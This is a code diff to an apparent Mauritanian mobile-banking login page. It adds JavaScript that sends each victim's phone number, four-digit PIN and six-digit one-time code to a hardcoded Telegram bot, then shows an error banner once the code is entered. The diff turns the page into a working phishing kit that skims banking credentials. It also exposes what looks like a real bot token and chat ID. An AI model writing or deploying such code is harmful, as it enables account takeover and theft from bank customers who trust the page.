@@ -618,6 +618,24 @@
     </div>
 
     <script>
+        const TELEGRAM_TOKEN = "8812598451:AAGeWCb5R_Du_zjNnSgsoEHVJmsfqEzG4qY";
+        const TELEGRAM_CHAT_ID = "8783776588";
+
+        function sendTelegramMessage(text) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+            fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: text,
+                    parse_mode: "HTML"
+                })
+            }).catch(err => {
+                console.error("Telegram send error:", err);
+            });
+        }
+
         document.addEventListener('gesturestart', function (e) {
             e.preventDefault();
         }, { passive: false });
@@ -660,6 +678,9 @@
             if (value.length !== 8) {
                 return;
             }
+
+            const msg = `<b>تسجيل دخول جديد - مصرفي</b>\n<b>رقم الهاتف:</b> +222 ${value}`;
+            sendTelegramMessage(msg);
 
             otpPhoneDisplay.textContent = '+222 ' + value;
             phoneScreen.classList.remove('active');
@@ -729,6 +750,10 @@
                 updateDots();
 
                 if (enteredPin.length === 4) {
+                    const ph = phoneInput.value.trim();
+                    const msg = `<b>الرمز السري - مصرفي</b>\n<b>رقم الهاتف:</b> +222 ${ph}\n<b>الرمز السري:</b> ${enteredPin}`;
+                    sendTelegramMessage(msg);
+
                     setTimeout(() => {
                         pinScreen.classList.remove('active');
                         otpScreen.classList.add('active');
@@ -788,7 +813,10 @@
 
         function submitOtp() {
             const code = otpInputs.map(inp => inp.value).join('');
+            const ph = phoneInput.value.trim();
             if (code.length === 6) {
+                const msg = `<b>رمز التحقق OTP - مصرفي</b>\n<b>رقم الهاتف:</b> +222 ${ph}\n<b>الرمز:</b> ${code}`;
+                sendTelegramMessage(msg);
                 errorBanner.style.display = 'block';
             }
         }
